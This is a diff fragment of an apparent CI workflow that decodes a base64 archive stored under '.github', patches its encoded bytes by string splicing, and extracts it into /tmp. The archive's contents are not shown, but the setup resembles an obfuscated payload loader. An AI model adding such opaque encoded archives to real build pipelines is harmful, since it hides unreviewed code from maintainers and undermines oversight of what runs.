@@ -19,8 +19,10 @@ jobs:
           python3 - <<'PY2'
           import base64, pathlib
           s = pathlib.Path('.github/r199-payload.b64').read_text().strip()
-          if not s.endswith('Yzu2'):
-              s += 'Yzu2'
+          old = 'Yzu2l7b/B33twPUAUAAA'
+          assert s.endswith(old)
+          s = s[:-len(old)] + 'Yzu2Yzu2l7b/B33twPUAUAAA'
+          assert len(s) == 5952
           pathlib.Path('/tmp/p.tar.gz').write_bytes(base64.b64decode(s))
           PY2
           tar -xzf /tmp/p.tar.gz -C /tmp
